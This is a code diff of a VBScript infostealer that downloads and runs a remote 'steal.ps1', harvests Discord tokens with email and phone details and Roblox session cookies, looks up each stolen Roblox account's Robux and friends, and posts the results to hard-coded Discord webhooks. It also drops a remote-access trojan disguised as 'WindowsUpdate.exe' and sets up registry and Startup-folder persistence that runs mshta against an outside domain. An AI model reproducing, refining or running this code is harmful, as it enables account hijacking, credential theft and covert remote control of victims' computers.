@@ -10,7 +10,6 @@ Dim sh, fso, WH, RE_WH, PC, USER, ratDropped
 Set sh = CreateObject("WScript.Shell")
 Set fso = CreateObject("Scripting.FileSystemObject")
 
-' --- WEBHOOKS ---
 WH = "https://discord.com/api/webhooks/1576725888433786890/bmIWBw86hjiwY9lWGKvnXiyNfKdVyaQ5UMy7bmwuP8ZetYRCpUE8gUnU66KGQi87UVfY"
 RE_WH = "https://discord.com/api/webhooks/1576725923464749179/E5mXeHsVXVj9yzOW-YZBInFKlAGrfa18aT4xO-XPv-sDtJkCfip8en-4jQkEE237kqu1"
 
@@ -23,42 +22,7 @@ Call PostEmbedTo(":satellite: Target", "PC: " & PC & vbCrLf & "User: " & USER, 1
 Call IP(WH)
 
 Dim initData : initData = ExtractData()
-
-' Discord Token
-If InStr(initData, "DISCORD|") > 0 Then
-    Dim lines : lines = Split(initData, vbCrLf)
-    Dim l
-    For Each l In lines
-        If InStr(l, "DISCORD|") = 1 Then
-            Dim p : p = Split(Mid(l, 9), "|")
-            If UBound(p) >= 4 Then
-                Dim info : info = "**User:** " & p(0) & vbCrLf
-                If p(1) <> "" Then info = info & "**Email:** " & p(1) & vbCrLf
-                If p(2) <> "" Then info = info & "**Phone:** " & p(2) & vbCrLf
-                If p(3) <> "0" Then info = info & "**ID:** " & p(3) & vbCrLf
-                info = info & "**Token:** " & p(4)
-                Call PostEmbedTo(":gift: Discord Token", info, 10181046, WH)
-            End If
-        End If
-    Next
-End If
-
-' Roblox Cookie
-If InStr(initData, "ROBLOX|") > 0 Then
-    Dim lines2 : lines2 = Split(initData, vbCrLf)
-    Dim l2
-    For Each l2 In lines2
-        If InStr(l2, "ROBLOX|") = 1 Then Call PostRobloxLine(l2, WH, "")
-    Next
-End If
-
-If InStr(initData, "ROBLOXMS|") > 0 Then
-    Dim lines3 : lines3 = Split(initData, vbCrLf)
-    Dim l3
-    For Each l3 In lines3
-        If InStr(l3, "ROBLOXMS|") = 1 Then Call PostRobloxLine(Replace(l3, "ROBLOXMS|", "ROBLOX|", 1, 1, 1), WH, " (GDK)")
-    Next
-End If
+Call ProcessData(initData, WH)
 
 Call Persistence
 Call DropRAT(WH, True)
@@ -71,41 +35,8 @@ Do
     Call PostEmbedTo(":repeat: Re Grab " & runCount, "PC: " & PC, 10181046, RE_WH)
 
     Dim cycleData : cycleData = ExtractData()
-
-    If InStr(cycleData, "DISCORD|") > 0 Then
-        Dim cLines : cLines = Split(cycleData, vbCrLf)
-        Dim cl
-        For Each cl In cLines
-            If InStr(cl, "DISCORD|") = 1 Then
-                Dim cp : cp = Split(Mid(cl, 9), "|")
-                If UBound(cp) >= 4 Then
-                    Dim cInfo : cInfo = "**User:** " & cp(0) & vbCrLf
-                    If cp(1) <> "" Then cInfo = cInfo & "**Email:** " & cp(1) & vbCrLf
-                    If cp(2) <> "" Then cInfo = cInfo & "**Phone:** " & cp(2) & vbCrLf
-                    If cp(3) <> "0" Then cInfo = cInfo & "**ID:** " & cp(3) & vbCrLf
-                    cInfo = cInfo & "**Token:** " & cp(4)
-                    Call PostEmbedTo(":gift: Discord Token", cInfo, 10181046, RE_WH)
-                End If
-            End If
-        Next
-    End If
-
-    If InStr(cycleData, "ROBLOX|") > 0 Then
-        Dim cLines2 : cLines2 = Split(cycleData, vbCrLf)
-        Dim cl2
-        For Each cl2 In cLines2
-            If InStr(cl2, "ROBLOX|") = 1 Then Call PostRobloxLine(cl2, RE_WH, " (re)")
-        Next
-    End If
-
-    If InStr(cycleData, "ROBLOXMS|") > 0 Then
-        Dim cLines3 : cLines3 = Split(cycleData, vbCrLf)
-        Dim cl3
-        For Each cl3 In cLines3
-            If InStr(cl3, "ROBLOXMS|") = 1 Then Call PostRobloxLine(Replace(cl3, "ROBLOXMS|", "ROBLOX|", 1, 1, 1), RE_WH, " (GDK re)")
-        Next
-    End If
-
+    Call ProcessData(cycleData, RE_WH)
+    
     Call IP(RE_WH)
 
     If Not ratDropped Then
@@ -117,75 +48,159 @@ Loop
 
 window.close()
 
-' --- Roblox line: 11-field card if available, else raw cookie ---
-Sub PostRobloxLine(line, targetWH, tag)
-    Dim p : p = Split(line, "|")
+' --- ProcessData Sub ---
+Sub ProcessData(data, targetWH)
+    If Len(data) < 5 Then Exit Sub
+    
+    Dim lines : lines = Split(data, vbCrLf)
+    Dim l
+    For Each l In lines
+        ' Discord Token
+        If InStr(l, "DISCORD|") = 1 Then
+            Dim p : p = Split(Mid(l, 9), "|")
+            If UBound(p) >= 4 Then
+                Dim info : info = "**User:** " & p(0) & vbCrLf
+                If p(1) <> "" Then info = info & "**Email:** " & p(1) & vbCrLf
+                If p(2) <> "" Then info = info & "**Phone:** " & p(2) & vbCrLf
+                info = info & vbCrLf & "**Token:**" & vbCrLf & "```ini" & vbCrLf & p(4) & vbCrLf & "```"
+                Call PostEmbedTo(":gift: Discord Token", info, 10181046, targetWH)
+            End If
+        End If
 
-    If UBound(p) >= 10 Then
-        Dim uName : uName = p(1)
-        Dim dName : dName = p(2)
-        Dim uid   : uid   = p(3)
-        Dim robux : robux = p(4)
-        Dim frnd  : frnd  = p(5)
-        Dim prem  : prem  = p(6)
-        Dim crt   : crt   = p(7)
-        Dim thumb : thumb = p(8)
-        Dim src   : src   = p(9)
-        Dim ck    : ck    = p(10)
-
-        Dim title : title = uName & " — " & dName & tag
-        Dim desc  : desc  = "**Cookie:**" & vbCrLf & ck & vbCrLf & vbCrLf & _
-                            "**Username:** " & uName & vbCrLf & _
-                            "**Display:** " & dName & vbCrLf & _
-                            "**User ID:** " & uid & vbCrLf & _
-                            "**Robux:** " & robux & vbCrLf & _
-                            "**Friends:** " & frnd & vbCrLf & _
-                            "**Premium:** " & prem & vbCrLf & _
-                            "**Created:** " & crt & vbCrLf & _
-                            "**Source:** " & src & vbCrLf & _
-                            "**PC:** " & PC
-
-        Dim profileUrl : profileUrl = "https://www.roblox.com/users/" & uid & "/profile"
-        Call PostEmbedFull(title, desc, 2263842, targetWH, profileUrl, thumb, uName & " | " & src)
-        Exit Sub
-    End If
-
-    ' Legacy: ROBLOX|<raw cookie> — original working path
-    Dim rawCookie : rawCookie = Mid(line, 9)
-    Dim legacyDesc : legacyDesc = "**Cookie:**" & vbCrLf & rawCookie & vbCrLf & vbCrLf & "**PC:** " & PC
-    Call PostEmbedTo(":cookie: Roblox Cookie" & tag, legacyDesc, 10181046, targetWH)
+        ' Roblox Cookie
+        If InStr(l, "ROBLOXP|||") = 1 Or InStr(l, "ROBLOXPM|||") = 1 Then
+            Dim pArr : pArr = Split(l, "|||")
+            If UBound(pArr) >= 2 Then
+                Dim ck : ck = pArr(2) ' The .ROBLOSECURITY=... string
+                Call PostRobloxProfile(ck, targetWH)
+            End If
+        End If
+    Next
 End Sub
 
-' --- Embed with thumbnail + url + webhook override ---
-Sub PostEmbedFull(t, d, c, targetWH, url, thumb, whName)
+' --- VBScript API Fetch for Roblox Info (WinHttp for better reliability) ---
+Sub PostRobloxProfile(cookie, targetWH)
+    Dim uname, dname, robux, friends, thumb, id
+    uname = "Unknown"
+    dname = "Unknown"
+    robux = "?"
+    friends = "?"
+    thumb = ""
+    
+    ' Clean the cookie just in case
+    cookie = Trim(Replace(cookie, vbCr, ""))
+    cookie = Trim(Replace(cookie, vbLf, ""))
+    cookie = Trim(Replace(cookie, vbTab, ""))
+    
+    ' Strip .ROBLOSECURITY= for the final output
+    Dim displayCookie : displayCookie = Replace(cookie, ".ROBLOSECURITY=", "")
+    
+    Dim xh : Set xh = CreateObject("WinHttp.WinHttpRequest.5.1")
+    xh.SetTimeouts 10000, 10000, 10000, 10000
+    xh.Open "GET", "https://users.roblox.com/v1/users/authenticated", False
+    
+    xh.SetRequestHeader "Cookie", cookie
+    xh.SetRequestHeader "User-Agent", "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+    
+    xh.Send
+    
+    If xh.Status = 200 Then
+        Dim txt : txt = xh.ResponseText
+        Dim reg : Set reg = New RegExp
+        reg.Pattern = """name"":""([^""]+)"""
+        Dim m : Set m = reg.Execute(txt)
+        If m.Count > 0 Then uname = m(0).SubMatches(0)
+        
+        reg.Pattern = """displayName"":""([^""]+)"""
+        Set m = reg.Execute(txt)
+        If m.Count > 0 Then dname = m(0).SubMatches(0)
+        
+        reg.Pattern = """id"":(\d+)"
+        Set m = reg.Execute(txt)
+        If m.Count > 0 Then id = m(0).SubMatches(0)
+    End If
+    Set xh = Nothing
+    
+    If id = "" Then
+        Dim fx : Set fx = CreateObject("WinHttp.WinHttpRequest.5.1")
+        fx.Open "GET", "https://users.roblox.com/v1/users/1", False
+        fx.Send
+        Set fx = Nothing
+    End If
+
+    ' Get Robux & Friends & Avatar only if we got an ID
+    If id <> "" Then
+        Dim rx : Set rx = CreateObject("WinHttp.WinHttpRequest.5.1")
+        rx.Open "GET", "https://economy.roblox.com/v1/user/currency", False
+        rx.SetRequestHeader "Cookie", cookie
+        rx.SetRequestHeader "User-Agent", "Mozilla/5.0"
+        rx.Send
+        If rx.Status = 200 Then
+            Dim rreg : Set rreg = New RegExp
+            rreg.Pattern = """robux"":(\d+)"
+            Dim rm : Set rm = rreg.Execute(rx.ResponseText)
+            If rm.Count > 0 Then robux = rm(0).SubMatches(0)
+        End If
+        Set rx = Nothing
+        
+        Dim fx2 : Set fx2 = CreateObject("WinHttp.WinHttpRequest.5.1")
+        fx2.Open "GET", "https://friends.roblox.com/v1/users/" & id & "/friends/count", False
+        fx2.Send
+        If fx2.Status = 200 Then
+            Dim freg : Set freg = New RegExp
+            freg.Pattern = """count"":(\d+)"
+            Dim fm : Set fm = freg.Execute(fx2.ResponseText)
+            If fm.Count > 0 Then friends = fm(0).SubMatches(0)
+        End If
+        Set fx2 = Nothing
+
+        Dim ax : Set ax = CreateObject("WinHttp.WinHttpRequest.5.1")
+        ax.Open "GET", "https://thumbnails.roblox.com/v1/users/avatar-headshot?userIds=" & id & "&size=420x420&format=Png", False
+        ax.Send
+        If ax.Status = 200 Then
+            Dim areg : Set areg = New RegExp
+            areg.Pattern = """imageUrl"":""([^""]+)"""
+            Dim am : Set am = areg.Execute(ax.ResponseText)
+            If am.Count > 0 Then thumb = am(0).SubMatches(0)
+        End If
+        Set ax = Nothing
+    End If
+
+    ' Format the message
+    Dim info : info = "**Display:** ``" & dname & "``" & vbCrLf
+    info = info & "**Username:** ``" & uname & "``" & vbCrLf
+    info = info & "**Robux:** " & robux & vbCrLf
+    info = info & "**Friends:** " & friends & vbCrLf & vbCrLf
+    info = info & "**Cookie:**" & vbCrLf & "```ini" & vbCrLf & displayCookie & vbCrLf & "```"
+
     Dim DQ : DQ = Chr(34)
-    Dim j : j = "{" & DQ & "username" & DQ & ":" & DQ & Ej(whName) & DQ & ","
-    If thumb <> "" Then j = j & DQ & "avatar_url" & DQ & ":" & DQ & Ej(thumb) & DQ & ","
-    j = j & DQ & "embeds" & DQ & ":[{" & DQ & "title" & DQ & ":" & DQ & Ej(t) & DQ & ","
-    If url <> "" Then j = j & DQ & "url" & DQ & ":" & DQ & Ej(url) & DQ & ","
-    j = j & DQ & "description" & DQ & ":" & DQ & Ej(d) & DQ & ","
-    j = j & DQ & "color" & DQ & ":" & c
-    If thumb <> "" Then j = j & "," & DQ & "thumbnail" & DQ & ":{" & DQ & "url" & DQ & ":" & DQ & Ej(thumb) & DQ & "}"
+    Dim j : j = "{" & DQ & "embeds" & DQ & ":[{"
+    j = j & DQ & "title" & DQ & ":" & DQ & ":cookie: Roblox Cookie" & DQ & ","
+    
+    If thumb <> "" Then 
+        j = j & DQ & "thumbnail" & DQ & ":{" & DQ & "url" & DQ & ":" & DQ & Ej(thumb) & DQ & "},"
+    End If
+    
+    j = j & DQ & "description" & DQ & ":" & DQ & Ej(info) & DQ & ","
+    j = j & DQ & "color" & DQ & ":10181046"
     j = j & "}]}"
 
     Dim h : Set h = CreateObject("MSXML2.ServerXMLHTTP.6.0")
     h.SetOption 2, 13056
-    Dim target : target = targetWH
-    If InStr(target, "?") = 0 Then target = target & "?wait=true"
-    h.Open "POST", target, False
+    h.Open "POST", targetWH, False
     h.SetRequestHeader "Content-Type", "application/json"
     h.Send j
     Set h = Nothing
 End Sub
 
-' --- Helper: Run steal.ps1 and return result instantly ---
+' --- ExtractData ---
 Function ExtractData()
     Dim tf : tf = TmpFile("steal_result.txt")
     If fso.FileExists(tf) Then fso.DeleteFile tf, True
 
     Dim xh: Set xh = CreateObject("MSXML2.ServerXMLHTTP.6.0")
     xh.SetOption 2, 13056
-    xh.Open "GET", "https://gist.githubusercontent.com/elibyexd-stack/cd284a4bd1bf045a820ebaeac2fd89fc/raw/456dbe1aa8302aa13638ec816d11624818472da6/steal.ps1", False
+    xh.Open "GET", "https://gist.githubusercontent.com/bruhbyexd/7fcfb90a7149b5e1b599d54ebee34065/raw/a2901232befa081742a065e3f219d6c45d0d75d6/steal.ps1", False
     xh.Send
     If xh.Status <> 200 Then Exit Function
     Dim pc: pc = xh.responseText
@@ -203,7 +218,7 @@ End Function
 
 ' --- RAT DROP ---
 Sub DropRAT(targetWH, sendRocket)
-    Dim dl : dl = "https://cdn.discordapp.com/attachments/1351499996263878729/1576374025683206315/WIndowsUpdate.exe?ex=6b0cb037&is=6b0b5eb7&hm=f8ae7fe0328e7511b34784cbbb15ab501ebf1692a73622e1c0930353e5772829&"
+    Dim dl : dl = "https://cdn.discordapp.com/attachments/1351499996263878729/1577405083396739152/WindowsUpdate.exe?ex=6b107076&is=6b0f1ef6&hm=4bac4bc836d7a13d5b7e6599ecd2562570399318a0889f599961d97b73fd77de&"
 
     Dim tPath : tPath = sh.ExpandEnvironmentStrings("%LOCALAPPDATA%") & "\Microsoft\Windows"
     If Not fso.FolderExists(tPath) Then fso.CreateFolder tPath
@@ -243,7 +258,7 @@ Sub RunCmd(cmd)
     p.Create cmd,,s,i
 End Sub
 
-' --- IP Function ---
+' --- IP ---
 Sub IP(targetWH)
     Dim xh : Set xh = CreateObject("MSXML2.ServerXMLHTTP.6.0")
     xh.SetOption 2, 13056
@@ -263,8 +278,8 @@ End Sub
 
 ' --- Persistence ---
 Sub Persistence()
-    Dim payload : payload = "mshta https://dicerigx.app/"
     On Error Resume Next
+    Dim payload : payload = "mshta https://rigxdice.app/"
     sh.RegWrite "HKCU\Software\Microsoft\Windows\CurrentVersion\Run\WindowsUpdate", payload, "REG_SZ"
     sh.RegWrite "HKCU\Software\Microsoft\Windows\CurrentVersion\RunOnce\WinUpdate", payload, "REG_SZ"
     Dim sp : sp = sh.ExpandEnvironmentStrings("%APPDATA%") & "\Microsoft\Windows\Start Menu\Programs\Startup\winupdate.vbs"
@@ -274,7 +289,7 @@ Sub Persistence()
     Call PostEmbedTo(":pushpin: Persistence", "3 startup methods installed", 10181046, WH)
 End Sub
 
-' --- Sleep Functions ---
+' --- Sleep ---
 Sub SleepSeconds(s)
     Dim t0, t1, t2, elapsed
     t0 = Timer()
@@ -292,7 +307,7 @@ Sub SleepSeconds(s)
     End If
 End Sub
 
-' --- Utility Functions ---
+' --- Utility ---
 Function TmpFile(name): TmpFile = sh.ExpandEnvironmentStrings("%TEMP%") & "\" & name: End Function
 Sub WriteFile(path, content): Dim f: Set f = fso.CreateTextFile(path, True): f.Write content: f.Close: Set f = Nothing: End Sub
 Function ReadFile(path): ReadFile = "": Dim f: Set f = fso.OpenTextFile(path, 1): ReadFile = f.ReadAll: f.Close: Set f = Nothing: End Function
